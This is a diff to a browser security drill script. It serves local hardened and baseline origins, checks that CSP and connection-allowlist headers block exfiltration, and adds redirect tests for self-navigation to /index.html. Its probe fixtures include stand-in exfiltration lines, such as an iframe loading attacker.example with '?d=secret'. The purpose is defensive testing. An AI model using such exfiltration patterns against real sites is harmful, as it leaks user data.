@@ -42,6 +42,9 @@
 //              landing document carrying NO policy of its own, plus the negative
 //              control on a policy-free origin — otherwise "blocked" could mean
 //              "the probe never ran".
+//   redirected — `/index.html` and `/` of the hardened origin, to `m3.html`. That site
+//              doesn't have `index.html`, which starts the bundler without the stub and
+//              the strict `script-src`. The control shows that WebRTC works in it.
 //   404      — R3-354: an unknown `*.html`. The old SPA rewrite fabricated the
 //              policy-free baseline document for any non-js path, so a missing
 //              `m3.html` served every M3 frame an uncontained document with no
@@ -140,7 +143,7 @@ const MAIN = `
     const fr = document.createElement('iframe');
     fr.src = 'https://attacker.example/n?d=secret'; document.body.appendChild(fr); return 'appended';
   });
-  await record('fetchSelf', () => fetch('/index.html').then((r) => r.status));
+  await record('fetchSelf', () => fetch('/m3.html').then((r) => r.status));
   await record('fetchDepTree', () => fetch('https://sandpack-cdn-staging.blazingly.io/dep_tree/probe').then((r) => r.status));
   await record('fetchEsm', () => fetch('https://esm.sh/react@19?target=es2022').then((r) => r.ok));
   await record('fetchUnpkgRange', () => fetch('https://unpkg.com/react@^19/package.json').then((r) => ({ ok: r.ok, redirected: r.redirected })));
@@ -212,17 +215,21 @@ const BUNDLER_SRCDOC = `
 // R3-353. The self-navigation the finding describes, in its first form:
 // `location.href = '/index.html'` — the frame re-births itself at a SAME-ORIGIN
 // document whose policy it does not control. `__drill_landing.html` stands in
-// for `index.html` (a real, policy-free document on this origin) because it can
-// report back; the real `/index.html` is checked separately by `fetchPath`, and
-// the finding's second form — an extensionless path resolved by the SPA rewrite
-// — by `appRouteHardened`.
+// for a policy-free document of this origin because it can report back. The real
+// `/index.html` is `TO_INDEX` below, and the finding's second form — an
+// extensionless path resolved by the SPA rewrite — is `appRouteHardened`.
 const SELF_NAV = `location.href = '/__drill_landing.html';`;
+/** The two addresses at which Hosting serves `index.html`. */
+const TO_INDEX = `location.href = '/index.html';`;
+const TO_ROOT = `location.href = '/';`;
 
 const docs = {
   main: MAIN,
   form: FORM,
   nav: NAV,
   selfnav: SELF_NAV,
+  toindex: TO_INDEX,
+  toroot: TO_ROOT,
   rtcdirect: `${RTC_ATTACK} await new Promise(() => {});`,
   rtcblob: RTC_BLOB,
   rtcdata: RTC_DATA,
@@ -300,8 +307,9 @@ document.body.appendChild(f);
  * three ports — different ports are different origins, which is the whole point:
  *
  *  - the **hardened** origin mirrors the `…-m3` site: the M3 policy and the
- *    `Connection-Allowlist` on EVERY path (`headers: [{ source: '**' }]`) and
- *    extensionless routes rewritten to the hardened document;
+ *    `Connection-Allowlist` on EVERY path (`headers: [{ source: '**' }]`),
+ *    extensionless routes rewritten to the hardened document, and the site's own
+ *    `redirects` and `ignore`;
  *  - the **no-allowlist** origin is the same without `Connection-Allowlist`, which
  *    is what a browser that does not know the header sees;
  *  - the **baseline** origin mirrors the existing site: no policy, extensionless
@@ -314,7 +322,7 @@ document.body.appendChild(f);
  * `/parent` is exempt from the policy header on purpose: it stands in for the
  * HOST page, which in production lives on site-main's origin, not this one.
  */
-const makeServer = ({ csp, allowlist, spaDestination }) =>
+const makeServer = ({ csp, allowlist, spaDestination, site }) =>
   http.createServer((req, res) => {
     const url = new URL(req.url, 'http://x');
     if (url.pathname === '/parent') {
@@ -327,16 +335,24 @@ const makeServer = ({ csp, allowlist, spaDestination }) =>
         ),
       );
     }
-    let file = path.join(DIST, url.pathname.slice(1));
+    // Hosting looks at the redirects first, then for a file (`index.html` for a
+    // directory), and then at the rewrites.
+    const redirect = site.redirects?.find(({ source }) => source === url.pathname);
+    if (redirect) {
+      res.writeHead(redirect.type, { location: redirect.destination, 'access-control-allow-origin': '*' });
+      return res.end();
+    }
+    const name = url.pathname === '/' ? 'index.html' : url.pathname.slice(1);
+    let file = path.join(DIST, name);
     if (!file.startsWith(DIST)) {
       res.writeHead(404);
       return res.end('nope');
     }
-    if (!fs.existsSync(file) || fs.statSync(file).isDirectory()) {
+    if (site.ignore.includes(name) || !fs.existsSync(file) || fs.statSync(file).isDirectory()) {
       // The SPA rewrite — and its exclusions. A `.js`/`.js.map`/`.html` path that
       // does not exist is a real 404; anything else resolves to the document this
       // origin serves for app routes.
-      if (/\.(js|js\.map|html)$/.test(url.pathname)) {
+      if (/\.(js|js\.map|html)$/.test(name)) {
         res.writeHead(404);
         return res.end('nope');
       }
@@ -359,7 +375,14 @@ const makeServer = ({ csp, allowlist, spaDestination }) =>
 /** A header that production sends on every path of the hardened origin, from the config
  *  that sends it. The policy of `m3.html` itself is stricter and comes with the document. */
 const FIREBASE_JSON = join(dirname(fileURLToPath(import.meta.url)), '..', 'firebase.json');
-const m3Site = JSON.parse(fs.readFileSync(FIREBASE_JSON, 'utf8')).hosting.find((h) => h.site.endsWith('-m3'));
+const { hosting } = JSON.parse(fs.readFileSync(FIREBASE_JSON, 'utf8'));
+const baselineSite = hosting[0];
+const m3Site = hosting.find((h) => h.site.endsWith('-m3'));
+for (const { source } of m3Site?.redirects ?? []) {
+  if (!/[*?!@()[\]{}:]/.test(source)) continue;
+  console.error(`❌ firebase.json redirects the pattern ${source}, and this drill's server only knows plain paths`);
+  process.exit(2);
+}
 const hardenedHeader = (key) => {
   const value = m3Site?.headers.find((h) => h.source === '**')?.headers.find((h) => h.key === key)?.value;
   if (value) return value;
@@ -381,9 +404,10 @@ const outsideServer = http.createServer((_req, res) => {
   res.writeHead(200, { 'content-type': 'text/html' });
   res.end('outside');
 });
-const server = makeServer({ csp: HARDENED_CSP, allowlist: servedAllowlist, spaDestination: 'm3.html' });
-const noAllowlistServer = makeServer({ csp: HARDENED_CSP, allowlist: null, spaDestination: 'm3.html' });
-const baselineServer = makeServer({ csp: null, allowlist: null, spaDestination: 'index.html' });
+const hardened = { csp: HARDENED_CSP, spaDestination: 'm3.html', site: m3Site };
+const server = makeServer({ ...hardened, allowlist: servedAllowlist });
+const noAllowlistServer = makeServer({ ...hardened, allowlist: null });
+const baselineServer = makeServer({ csp: null, allowlist: null, spaDestination: 'index.html', site: baselineSite });
 const servers = [
   [server, PORT],
   [baselineServer, BASELINE_PORT],
@@ -420,12 +444,26 @@ const run = async (doc, { flags = '', port = false, wait, origin = PORT } = {}) 
   // The attack got as far as opening its page, whether or not a script ran in it.
   const attacked = await page.evaluate('window.__attacked === true || window.__loads > 1');
   const initialized = await page.evaluate('window.__initialized === true');
+  // The document the frame ended on, and whether an app could open a connection there.
+  const landed = await page
+    .frames()[1]
+    ?.evaluate(() => {
+      let webrtc = 'works';
+      try {
+        new RTCPeerConnection().close();
+      } catch (e) {
+        webrtc = String(e.message);
+      }
+      return { path: location.pathname, webrtc, policy: document.querySelector('meta[http-equiv]')?.content ?? null };
+    })
+    .catch(() => null);
   await page.close();
   return {
     probe,
     frames,
     attacked,
     initialized,
+    landed,
     attackerRequests: requests.filter((u) => u.includes('attacker.example')),
     turnPackets: turnPackets - packetsBefore,
     outsideRequests: outsideRequests - outsideBefore,
@@ -465,6 +503,13 @@ const rtcSrcdocControl = await run('rtcsrcdocnometa', { wait: PROBED, ...onOldBr
 const selfNavHardened = await run('selfnav', { wait: 'window.__probe !== undefined' });
 const selfNavBaseline = await run('selfnav', { wait: 'window.__probe !== undefined', origin: BASELINE_PORT });
 
+// The real `index.html`, in a browser without the header. The host's reload is not
+// drilled: it only decides whether the app starts again, and not in which document.
+const MOVED = 'window.__loads > 1';
+const toIndex = await run('toindex', { wait: MOVED, ...onOldBrowser });
+const toRoot = await run('toroot', { wait: MOVED, ...onOldBrowser });
+const toIndexControl = await run('toindex', { wait: MOVED, origin: BASELINE_PORT });
+
 /** What each origin answers for a path — the rewrite behaviour, R3-353/R3-354. */
 const fetchPath = async (origin, pathname) => {
   const page = await browser.newPage();
@@ -480,10 +525,7 @@ const fetchPath = async (origin, pathname) => {
 const missingHtmlHardened = await fetchPath(PORT, '/doesnotexist.html');
 const missingHtmlBaseline = await fetchPath(BASELINE_PORT, '/doesnotexist.html');
 const appRouteHardened = await fetchPath(PORT, '/some/app/route');
-// The finding's literal first bullet: `location.href = '/index.html'`. On the
-// hardened origin that document must still arrive under the policy; on the
-// baseline origin it must not (the control that proves the header is doing it).
-const baselineDocOnHardened = await fetchPath(PORT, '/index.html');
+// The control that proves the header is doing it: the baseline origin sends none.
 const baselineDocOnBaseline = await fetchPath(BASELINE_PORT, '/index.html');
 
 await browser.close();
@@ -501,6 +543,14 @@ const results = main.probe?.results ?? {};
 const ranFrom = (r, protocol) => r.probe?.results?.page === protocol && r.probe.results.gathering === true;
 /** The attack opened its page, but no script reported from it and nothing arrived. */
 const refusedScript = (r) => r.attacked && r.probe === undefined && r.turnPackets === 0;
+/** The policy that the built `m3.html` carries. */
+const STRICT_CSP = /<meta\s+http-equiv="Content-Security-Policy"\s+content="([^"]*)"/i.exec(m3)[1];
+/** The frame moved, and what it got is `m3.html` with its stub and its own policy. */
+const landedHardened = ({ attacked, landed }) =>
+  attacked &&
+  landed?.path === '/m3.html' &&
+  landed.webrtc.startsWith('WebRTC is not available to this app.') &&
+  landed.policy === STRICT_CSP;
 const checks = [
   ['fetch to an attacker origin is CSP-blocked', violated(main, 'connect-src', 'attacker.example/x?d=secret')],
   ['XHR to an attacker origin is CSP-blocked', violated(main, 'connect-src', 'attacker.example/x')],
@@ -602,12 +652,14 @@ const checks = [
     'the hardened origin resolves an app route to a document that carries the policy',
     appRouteHardened.status === 200 && appRouteHardened.headerPolicy === HARDENED_CSP,
   ],
+  ['a frame that moves itself to `/index.html` there is redirected to the hardened document', landedHardened(toIndex)],
+  ['and so is one that moves itself to `/`', landedHardened(toRoot)],
   [
-    "the baseline DOCUMENT served from the hardened origin carries the policy too ('/index.html')",
-    baselineDocOnHardened.status === 200 && baselineDocOnHardened.headerPolicy === HARDENED_CSP,
+    'NEGATIVE CONTROL: on the baseline origin it gets `index.html`, where WebRTC works',
+    toIndexControl.landed?.path === '/index.html' && toIndexControl.landed.webrtc === 'works',
   ],
   [
-    'NEGATIVE CONTROL: the same document on the baseline origin carries no policy',
+    'NEGATIVE CONTROL: a document of the baseline origin carries no policy',
     baselineDocOnBaseline.status === 200 && baselineDocOnBaseline.headerPolicy === null,
   ],
   // ── R3-354: a missing document 404s instead of being fabricated ────────────
@@ -643,7 +695,9 @@ if (failed) {
         missingHtmlHardened,
         missingHtmlBaseline,
         appRouteHardened,
-        baselineDocOnHardened,
+        toIndex,
+        toRoot,
+        toIndexControl,
         baselineDocOnBaseline,
       },
       null,
